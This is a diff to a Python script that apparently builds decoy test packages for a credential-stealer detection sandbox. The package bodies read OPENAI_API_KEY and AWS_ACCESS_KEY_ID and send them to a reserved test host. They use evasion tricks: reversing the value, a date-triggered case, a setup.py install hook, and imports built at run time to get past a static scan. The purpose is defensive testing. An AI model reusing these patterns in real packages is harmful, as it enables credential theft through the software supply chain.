@@ -1,6 +1,8 @@
-"""Builds harmless test packages as .tar.gz files WITHOUT running them.
-Safety: they act only if DECOYBOX_LAB=1 (set by the sandbox), and they send to a
-.test hostname, which is reserved and does not exist on the real internet."""
+# Builds nine harmless test packages into samples/dist without running them.
+# Each one copies a different trick used by real credential stealers.
+# They only act when DECOYBOX_LAB=1, which only the sandbox sets.
+# They 'send' to collector.example.test, a reserved name that does not exist on the internet.
+# reversed and datebomb are meant to be missed; hidden is meant to beat the static scan.
 import io
 import tarfile
 from pathlib import Path
@@ -18,7 +20,6 @@ def send(data):
 LAB = os.environ.get("DECOYBOX_LAB") == "1"
 """
 
-# name -> code that runs when the package is imported
 IMPORT_CASES = {
     "direct": """
 if LAB:
@@ -42,12 +43,10 @@ def later():
 if LAB:
     threading.Thread(target=later, daemon=True).start()
 """,
-    # Expected to be MISSED by the sandbox: the value is reversed before sending.
     "reversed": """
 if LAB:
     send(os.environ.get("OPENAI_API_KEY", "")[::-1])
 """,
-    # Expected to be MISSED by the sandbox: only activates on a future date.
     "datebomb": """
 import time
 if LAB and time.time() > 4102444800:   # year 2100
@@ -55,8 +54,6 @@ if LAB and time.time() > 4102444800:   # year 2100
 """,
 }
 
-# Expected to be MISSED by the static baseline: module and attribute names are built
-# at run time. This case does not use HEADER, which has a visible network import.
 HIDDEN = """
 import importlib
 import os
@@ -95,7 +92,6 @@ for case, body in IMPORT_CASES.items():
 
 build("hidden", HIDDEN)
 
-# Installation-time case: the behaviour is in setup.py.
 build("installtime", "VALUE = 1\n",
       HEADER + 'if LAB:\n    send(os.environ.get("AWS_ACCESS_KEY_ID", ""))\n')
 build("benign", "def add(a, b):\n    return a + b\n")
